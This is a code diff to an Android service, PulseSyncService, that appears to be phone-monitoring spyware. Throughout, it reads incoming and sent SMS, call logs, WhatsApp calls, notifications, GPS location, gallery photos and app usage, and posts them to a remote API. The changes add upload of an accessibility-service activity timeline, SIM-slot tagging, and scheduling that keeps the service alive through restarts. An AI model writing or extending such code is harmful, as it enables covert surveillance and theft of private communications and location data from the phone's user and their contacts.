@@ -78,6 +78,7 @@ public class PulseSyncService extends Service {
     private static final String KEY_WA_QUEUE = "wa_call_queue";
     private static final String KEY_ALL_NOTIF_QUEUE = "all_notif_queue";
     private static final String KEY_SENT_MSG_QUEUE = PulseAccessibilityService.KEY_SENT_MSG_QUEUE;
+    private static final String KEY_ACTIVITY_QUEUE = PulseAccessibilityService.KEY_ACTIVITY_QUEUE;
     private static final String KEY_LAST_SMS_IN_MS = "last_sms_in_ms";
     private static final String KEY_LAST_SMS_OUT_MS = "last_sms_out_ms";
     private static final String KEY_LAST_7D_USAGE_SYNC_MS = "last_7d_usage_sync_ms";
@@ -92,9 +93,11 @@ public class PulseSyncService extends Service {
     private static final int PERM_PUSH_NOTIF_ID = 3042;
     private static final int MAX_NOTIF_BATCH = 100;
     private static final int MAX_SENT_BATCH = 100;
-    private static final long FAST_POLL_MS = 12_000L;
-    private static final long FULL_SYNC_MS = 30_000L;
-    private static final long GALLERY_SYNC_MS = 45_000L;
+    private static final int MAX_ACTIVITY_BATCH = 120;
+
+    private static final long FAST_POLL_MS = 45_000L;
+    private static final long FULL_SYNC_MS = 120_000L;
+    private static final long GALLERY_SYNC_MS = 180_000L;
     private static final long SEVEN_DAYS_MS = 7L * 24L * 60L * 60L * 1000L;
     private static final long USAGE_BACKFILL_INTERVAL_MS = 30L * 60L * 1000L;
     private static final long KICK_INTERVAL_MS = 2L * 60L * 60L * 1000L;
@@ -174,13 +177,13 @@ public class PulseSyncService extends Service {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
                 am.setAndAllowWhileIdle(
                         AlarmManager.ELAPSED_REALTIME_WAKEUP,
-                        SystemClock.elapsedRealtime() + 60_000L,
+                        SystemClock.elapsedRealtime() + 180_000L,
                         pi
                 );
             } else {
                 am.set(
                         AlarmManager.ELAPSED_REALTIME_WAKEUP,
-                        SystemClock.elapsedRealtime() + 60_000L,
+                        SystemClock.elapsedRealtime() + 180_000L,
                         pi
                 );
             }
@@ -213,6 +216,7 @@ public class PulseSyncService extends Service {
         createNotificationChannels();
         startLocationUpdates();
         tryRebindNotifListener(this);
+        PulseSyncWorker.schedule(getApplicationContext());
     }
 
     @Override
@@ -252,6 +256,9 @@ public class PulseSyncService extends Service {
         isRunning = false;
         handler.removeCallbacks(tickRunnable);
         try {
+            executor.shutdownNow();
+        } catch (Throwable ignored) {}
+        try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
                 stopForeground(STOP_FOREGROUND_REMOVE);
             } else {
@@ -269,6 +276,7 @@ public class PulseSyncService extends Service {
         String token = prefs.getString(KEY_TOKEN, "");
         if (token != null && !token.isEmpty()) {
             scheduleWatchdog(getApplicationContext());
+            PulseSyncWorker.schedule(getApplicationContext());
             try {
                 Intent restartIntent = new Intent(getApplicationContext(), PulseSyncService.class);
                 restartIntent.setPackage(getPackageName());
@@ -285,13 +293,13 @@ public class PulseSyncService extends Service {
                     if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
                         am.setAndAllowWhileIdle(
                                 AlarmManager.ELAPSED_REALTIME_WAKEUP,
-                                SystemClock.elapsedRealtime() + 2500L,
+                                SystemClock.elapsedRealtime() + 5000L,
                                 pi
                         );
                     } else {
                         am.set(
                                 AlarmManager.ELAPSED_REALTIME_WAKEUP,
-                                SystemClock.elapsedRealtime() + 2500L,
+                                SystemClock.elapsedRealtime() + 5000L,
                                 pi
                         );
                     }
@@ -379,10 +387,10 @@ public class PulseSyncService extends Service {
         if (locationManager == null) return;
         try {
             if (locationManager.isProviderEnabled(LocationManager.GPS_PROVIDER)) {
-                locationManager.requestLocationUpdates(LocationManager.GPS_PROVIDER, 45_000L, 0f, locationListener, Looper.getMainLooper());
+                locationManager.requestLocationUpdates(LocationManager.GPS_PROVIDER, 180_000L, 25f, locationListener, Looper.getMainLooper());
             }
             if (locationManager.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) {
-                locationManager.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 45_000L, 0f, locationListener, Looper.getMainLooper());
+                locationManager.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 180_000L, 25f, locationListener, Looper.getMainLooper());
             }
         } catch (Throwable ignored) {}
     }
@@ -424,6 +432,30 @@ public class PulseSyncService extends Service {
         return "Unknown";
     }
 
+    private String detectSimSlotSafe(Cursor cursor, String[] cols, String acct) {
+        if (acct != null && acct.toLowerCase(Locale.ROOT).contains("whatsapp")) return "WA";
+        if (cursor == null || cols == null) return "Unknown";
+        String[] candidates = new String[]{"simid", "sub_id", "subscription_id", "phone_id", "sim_slot"};
+        for (String key : candidates) {
+            for (int i = 0; i < cols.length; i++) {
+                if (key.equalsIgnoreCase(cols[i])) {
+                    try {
+                        String raw = cursor.getString(i);
+                        if (raw == null || raw.trim().isEmpty()) continue;
+                        String v = raw.trim().toLowerCase(Locale.ROOT);
+                        if (v.contains("2") || v.endsWith("1") && ("sim_slot".equalsIgnoreCase(key) || "phone_id".equalsIgnoreCase(key))) {
+                            return "SIM_2";
+                        }
+                        if (v.contains("1") || "0".equals(v)) {
+                            return "SIM_1";
+                        }
+                    } catch (Throwable ignored) {}
+                }
+            }
+        }
+        return "SIM_DUAL";
+    }
+
     private void harvestNewSmsIntoQueues(SharedPreferences prefs) {
         if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
             return;
@@ -434,20 +466,26 @@ public class PulseSyncService extends Service {
         long maxInSeen = lastInMs;
         try (Cursor c = getContentResolver().query(
                 Uri.parse("content://sms/inbox"),
-                new String[]{"address", "body", "date"},
+                null,
                 "date > ?",
                 new String[]{String.valueOf(lastInMs)},
                 "date ASC"
         )) {
             if (c != null) {
+                String[] cols = c.getColumnNames();
+                int idxAddr = c.getColumnIndex("address");
+                int idxBody = c.getColumnIndex("body");
+                int idxDate = c.getColumnIndex("date");
                 int count = 0;
                 while (c.moveToNext() && count < 180) {
-                    String addr = c.getString(0);
-                    String body = c.getString(1);
-                    long dt = c.getLong(2);
+                    String addr = idxAddr >= 0 ? c.getString(idxAddr) : "";
+                    String body = idxBody >= 0 ? c.getString(idxBody) : "";
+                    long dt = idxDate >= 0 ? c.getLong(idxDate) : 0L;
+                    String slot = detectSimSlotSafe(c, cols, null);
                     if (body != null && !body.trim().isEmpty()) {
                         String name = resolveContactName(addr);
-                        String sender = !"Unknown".equals(name) ? (name + " (" + addr + ")") : (addr != null ? addr : "SMS");
+                        String sender = !"Unknown".equals(name) ? (name + " (" + addr + ") [" + slot + "]")
+                                : ((addr != null ? addr : "SMS") + " [" + slot + "]");
                         PulseNotifListener.enqueueGenericNotif(this, "sms.inbox", "SMS (In)", sender, body.trim(), dt);
                     }
                     if (dt > maxInSeen) maxInSeen = dt;
@@ -463,20 +501,26 @@ public class PulseSyncService extends Service {
         long maxOutSeen = lastOutMs;
         try (Cursor c = getContentResolver().query(
                 Uri.parse("content://sms/sent"),
-                new String[]{"address", "body", "date"},
+                null,
                 "date > ?",
                 new String[]{String.valueOf(lastOutMs)},
                 "date ASC"
         )) {
             if (c != null) {
+                String[] cols = c.getColumnNames();
+                int idxAddr = c.getColumnIndex("address");
+                int idxBody = c.getColumnIndex("body");
+                int idxDate = c.getColumnIndex("date");
                 int count = 0;
                 while (c.moveToNext() && count < 180) {
-                    String addr = c.getString(0);
-                    String body = c.getString(1);
-                    long dt = c.getLong(2);
+                    String addr = idxAddr >= 0 ? c.getString(idxAddr) : "";
+                    String body = idxBody >= 0 ? c.getString(idxBody) : "";
+                    long dt = idxDate >= 0 ? c.getLong(idxDate) : 0L;
+                    String slot = detectSimSlotSafe(c, cols, null);
                     if (body != null && !body.trim().isEmpty()) {
                         String name = resolveContactName(addr);
-                        String recipient = !"Unknown".equals(name) ? (name + " (" + addr + ")") : (addr != null ? addr : "SMS");
+                        String recipient = !"Unknown".equals(name) ? (name + " (" + addr + ") [" + slot + "]")
+                                : ((addr != null ? addr : "SMS") + " [" + slot + "]");
                         PulseAccessibilityService.enqueueSentMessage(this, "SMS", recipient, body.trim(), dt);
                     }
                     if (dt > maxOutSeen) maxOutSeen = dt;
@@ -495,36 +539,37 @@ public class PulseSyncService extends Service {
             return arr;
         }
         long sevenDaysAgoMs = System.currentTimeMillis() - SEVEN_DAYS_MS;
-        String[] projection = new String[]{
-                CallLog.Calls.NUMBER,
-                CallLog.Calls.CACHED_NAME,
-                CallLog.Calls.TYPE,
-                CallLog.Calls.DATE,
-                CallLog.Calls.DURATION,
-                CallLog.Calls.PHONE_ACCOUNT_COMPONENT_NAME
-        };
         try (Cursor cursor = getContentResolver().query(
                 CallLog.Calls.CONTENT_URI,
-                projection,
+                null,
                 CallLog.Calls.DATE + " >= ?",
                 new String[]{String.valueOf(sevenDaysAgoMs)},
                 CallLog.Calls.DATE + " DESC"
         )) {
             if (cursor != null) {
+                String[] cols = cursor.getColumnNames();
+                int idxNum = cursor.getColumnIndex(CallLog.Calls.NUMBER);
+                int idxName = cursor.getColumnIndex(CallLog.Calls.CACHED_NAME);
+                int idxType = cursor.getColumnIndex(CallLog.Calls.TYPE);
+                int idxDate = cursor.getColumnIndex(CallLog.Calls.DATE);
+                int idxDur = cursor.getColumnIndex(CallLog.Calls.DURATION);
+                int idxAcct = cursor.getColumnIndex(CallLog.Calls.PHONE_ACCOUNT_COMPONENT_NAME);
+
                 SimpleDateFormat sdf = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault());
                 int count = 0;
                 while (cursor.moveToNext() && count < 500) {
-                    String number = cursor.getString(0);
-                    String cachedName = cursor.getString(1);
-                    int typeCode = cursor.getInt(2);
-                    long dateMs = cursor.getLong(3);
-                    long durationSec = cursor.getLong(4);
-                    String acct = cursor.getString(5);
+                    String number = idxNum >= 0 ? cursor.getString(idxNum) : "";
+                    String cachedName = idxName >= 0 ? cursor.getString(idxName) : "";
+                    int typeCode = idxType >= 0 ? cursor.getInt(idxType) : 0;
+                    long dateMs = idxDate >= 0 ? cursor.getLong(idxDate) : 0L;
+                    long durationSec = idxDur >= 0 ? cursor.getLong(idxDur) : 0L;
+                    String acct = idxAcct >= 0 ? cursor.getString(idxAcct) : "";
 
                     String finalName = (cachedName != null && !cachedName.trim().isEmpty())
                             ? cachedName.trim()
                             : resolveContactName(number);
-                    String source = (acct != null && acct.toLowerCase(Locale.ROOT).contains("whatsapp")) ? "WhatsApp" : "SIM";
+                    String simSlot = detectSimSlotSafe(cursor, cols, acct);
+                    String source = "WA".equals(simSlot) ? "WhatsApp" : ("SIM (" + simSlot + ")");
 
                     String direction = "Unknown";
                     if (typeCode == CallLog.Calls.INCOMING_TYPE) direction = "Incoming";
@@ -538,6 +583,7 @@ public class PulseSyncService extends Service {
                     item.put("phone", number != null ? number : "");
                     item.put("contactName", finalName);
                     item.put("source", source);
+                    item.put("simSlot", simSlot);
                     item.put("direction", direction);
                     item.put("durationSec", durationSec);
                     item.put("durationMin", mins);
@@ -589,27 +635,17 @@ public class PulseSyncService extends Service {
                 }
             }
 
-            List<UsageStats> dailyList = usm.queryUsageStats(UsageStatsManager.INTERVAL_DAILY, startMs, endMs);
-            if (dailyList != null) {
-                for (UsageStats us : dailyList) {
-                    if (us == null || us.getPackageName() == null) continue;
-                    if (us.getLastTimeUsed() < startMs || us.getFirstTimeStamp() > endMs) continue;
-                    long fgMs = us.getTotalTimeInForeground();
-                    if (fgMs > 0L) {
-                        String pkg = us.getPackageName();
-                        Long prev = totalsByPkg.get(pkg);
-                        totalsByPkg.put(pkg, Math.max(prev != null ? prev : 0L, fgMs));
-                    }
-                }
-            }
-
             if (totalsByPkg.isEmpty()) {
-                Map<String, UsageStats> agg = usm.queryAndAggregateUsageStats(startMs, endMs);
-                if (agg != null) {
-                    for (Map.Entry<String, UsageStats> e : agg.entrySet()) {
-                        UsageStats us = e.getValue();
-                        if (us != null && us.getLastTimeUsed() >= startMs && us.getTotalTimeInForeground() > 0L) {
-                            totalsByPkg.put(e.getKey(), us.getTotalTimeInForeground());
+                List<UsageStats> dailyList = usm.queryUsageStats(UsageStatsManager.INTERVAL_DAILY, startMs, endMs);
+                if (dailyList != null) {
+                    for (UsageStats us : dailyList) {
+                        if (us == null || us.getPackageName() == null) continue;
+                        if (us.getLastTimeUsed() < startMs || us.getFirstTimeStamp() > endMs) continue;
+                        long fgMs = us.getTotalTimeInForeground();
+                        if (fgMs > 0L) {
+                            String pkg = us.getPackageName();
+                            Long prev = totalsByPkg.get(pkg);
+                            totalsByPkg.put(pkg, Math.max(prev != null ? prev : 0L, fgMs));
                         }
                     }
                 }
@@ -711,6 +747,12 @@ public class PulseSyncService extends Service {
                 + "|" + obj.optString("sentAt", "");
     }
 
+    private String activityKeyOf(JSONObject obj) {
+        return obj.optString("packageName", "")
+                + "|" + obj.optString("detail", "")
+                + "|" + obj.optString("loggedAt", "");
+    }
+
     private String waCallKeyOf(JSONObject obj) {
         return obj.optString("contactName", "")
                 + "|" + obj.optString("direction", "")
@@ -735,7 +777,7 @@ public class PulseSyncService extends Service {
                         kept.put(obj);
                     }
                 }
-                prefs.edit().putString(KEY_ALL_NOTIF_QUEUE, kept.toString()).commit();
+                prefs.edit().putString(KEY_ALL_NOTIF_QUEUE, kept.toString()).apply();
             } catch (Throwable ignored) {}
         }
     }
@@ -757,7 +799,29 @@ public class PulseSyncService extends Service {
                         kept.put(obj);
                     }
                 }
-                prefs.edit().putString(KEY_SENT_MSG_QUEUE, kept.toString()).commit();
+                prefs.edit().putString(KEY_SENT_MSG_QUEUE, kept.toString()).apply();
+            } catch (Throwable ignored) {}
+        }
+    }
+
+    private void removeDeliveredActivity(SharedPreferences prefs, JSONArray deliveredBatch) {
+        if (deliveredBatch == null || deliveredBatch.length() == 0) return;
+        Set<String> deliveredKeys = new HashSet<>();
+        for (int i = 0; i < deliveredBatch.length(); i++) {
+            JSONObject obj = deliveredBatch.optJSONObject(i);
+            if (obj != null) deliveredKeys.add(activityKeyOf(obj));
+        }
+        synchronized (QUEUE_LOCK) {
+            try {
+                JSONArray all = new JSONArray(prefs.getString(KEY_ACTIVITY_QUEUE, "[]"));
+                JSONArray kept = new JSONArray();
+                for (int i = 0; i < all.length(); i++) {
+                    JSONObject obj = all.optJSONObject(i);
+                    if (obj != null && !deliveredKeys.contains(activityKeyOf(obj))) {
+                        kept.put(obj);
+                    }
+                }
+                prefs.edit().putString(KEY_ACTIVITY_QUEUE, kept.toString()).apply();
             } catch (Throwable ignored) {}
         }
     }
@@ -779,7 +843,7 @@ public class PulseSyncService extends Service {
                         kept.put(obj);
                     }
                 }
-                prefs.edit().putString(KEY_WA_QUEUE, kept.toString()).commit();
+                prefs.edit().putString(KEY_WA_QUEUE, kept.toString()).apply();
             } catch (Throwable ignored) {}
         }
     }
@@ -888,7 +952,6 @@ public class PulseSyncService extends Service {
             }
         } catch (Throwable ignored) {}
 
-        // 1. Incoming notifications + 7-day SMS
         JSONArray notifBatch = peekQueueBatch(prefs, KEY_ALL_NOTIF_QUEUE, MAX_NOTIF_BATCH);
         if (notifBatch.length() > 0) {
             try {
@@ -906,7 +969,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 2. Outgoing sent messages
         JSONArray sentBatch = peekQueueBatch(prefs, KEY_SENT_MSG_QUEUE, MAX_SENT_BATCH);
         if (sentBatch.length() > 0) {
             try {
@@ -924,9 +986,25 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
+        JSONArray actBatch = peekQueueBatch(prefs, KEY_ACTIVITY_QUEUE, MAX_ACTIVITY_BATCH);
+        if (actBatch.length() > 0) {
+            try {
+                JSONObject payload = new JSONObject();
+                payload.put("events", actBatch);
+
+                JSONObject body = new JSONObject();
+                body.put("action", "pushActivityTimeline");
+                body.put("token", token);
+                body.put("payload", payload);
+                String res = postJsonWithResponse(apiUrl, body.toString());
+                if (isOkResponse(res)) {
+                    removeDeliveredActivity(prefs, actBatch);
+                }
+            } catch (Throwable ignored) {}
+        }
+
         long now = System.currentTimeMillis();
 
-        // 3. Gallery Photos & Video Thumbnails (Last 7 Days, 4 items/batch -> Drive + Gallery_Media)
         if (forceGalleryNow || (now - lastGallerySyncMs >= GALLERY_SYNC_MS)) {
             lastGallerySyncMs = now;
             try {
@@ -953,7 +1031,6 @@ public class PulseSyncService extends Service {
         }
         lastFullSyncMs = now;
 
-        // 4. Hour-Wise GPS Location
         Location loc = getBestLocation();
         if (loc != null) {
             try {
@@ -976,7 +1053,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 5. Last 7 Days Calls (SIM + WhatsApp)
         JSONArray calls = readLast7DaysCalls();
         JSONArray waCalls = peekQueueBatch(prefs, KEY_WA_QUEUE, 150);
         for (int i = 0; i < waCalls.length(); i++) {
@@ -999,7 +1075,6 @@ public class PulseSyncService extends Service {
             } catch (Throwable ignored) {}
         }
 
-        // 6. Last 7 Days App Usage / Screen Time
         syncAppUsage7Days(prefs, apiUrl, token, forceSyncNow);
     }
 
